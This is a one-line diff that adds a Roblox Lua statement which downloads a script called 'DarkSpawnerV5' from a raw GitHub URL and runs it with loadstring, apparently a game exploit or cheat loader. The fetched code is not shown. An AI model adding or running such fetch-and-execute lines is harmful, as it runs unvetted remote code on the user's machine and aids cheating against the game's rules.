@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://raw.githubusercontent.com/jdkduejdo/ForDark/refs/heads/main/DarkSpawnerV5"))()
